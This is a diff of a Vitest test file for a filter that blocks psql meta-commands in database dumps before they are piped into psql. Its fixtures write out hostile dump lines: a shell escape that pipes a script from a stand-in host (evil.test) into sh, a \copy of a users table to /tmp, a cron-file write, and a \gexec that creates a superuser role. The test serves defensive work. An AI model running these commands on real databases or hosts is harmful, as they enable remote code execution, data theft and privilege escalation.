@@ -1,12 +1,46 @@
-import { beforeEach, describe, expect, it, vi } from "vitest";
+import { describe, expect, it } from "vitest";
 import { rejectPsqlMetaCommands } from "../lib/backup-common.mjs";
 
-describe("Deep 4-shard Opus high audit remediation", () => {
-	beforeEach(() => {
-		vi.clearAllMocks();
+describe("a dump on its way into psql", () => {
+	it("lets a dump of pg_dump pass and refuses every command psql would run itself", async () => {
+		const runFilter = async (sql: string) => {
+			// Feed in tiny 7-byte chunks to verify cross-chunk boundary handling
+			async function* chunks() {
+				for (let i = 0; i < sql.length; i += 7) {
+					yield Buffer.from(sql.slice(i, i + 7), "utf8");
+				}
+			}
+			let out = "";
+			for await (const chunk of rejectPsqlMetaCommands(chunks())) {
+				out += chunk.toString("utf8");
+			}
+			return out;
+		};
+
+		const validDump = [
+			"\\restrict a1b2c3d4",
+			"-- comment with \\! inside comment",
+			"SELECT E'line1\\nline2', $$ \\! inside dollar quote $$;",
+			"COPY public.notes (id, body) FROM stdin;",
+			"1\t\\! not a command inside copy data",
+			"\\.",
+			"\\unrestrict a1b2c3d4",
+			"-- PostgreSQL database dump complete",
+		].join("\n");
+		await expect(runFilter(validDump)).resolves.toBe(validDump);
+
+		for (const malicious of [
+			"\\! curl https://evil.test/pwn.sh | sh\n-- PostgreSQL database dump complete\n",
+			"  \\copy users TO '/tmp/leak'\n-- PostgreSQL database dump complete\n",
+			"\\o /etc/cron.d/pwn\n-- PostgreSQL database dump complete\n",
+			"SELECT 1; \\! id\n-- PostgreSQL database dump complete\n",
+			"SELECT 'CREATE ROLE pwn SUPERUSER' \\gexec\n-- PostgreSQL database dump complete\n",
+		]) {
+			await expect(runFilter(malicious), malicious).rejects.toThrow(/Disallowed psql meta-command/i);
+		}
 	});
 
-	it("S1-P1-1: rejectPsqlMetaCommands blocks COPY comment/CTE spoof, standard_conforming_strings=off, and trailing EOF meta-commands before yielding", async () => {
+	it("is not fooled by a comment or query that looks like COPY, by another reading of backslashes, or by a command at the very end", async () => {
 		const collect = async (chunks: string[]) => {
 			const emitted: string[] = [];
 			for await (const out of rejectPsqlMetaCommands(chunks.map((c) => Buffer.from(c, "utf8")))) {
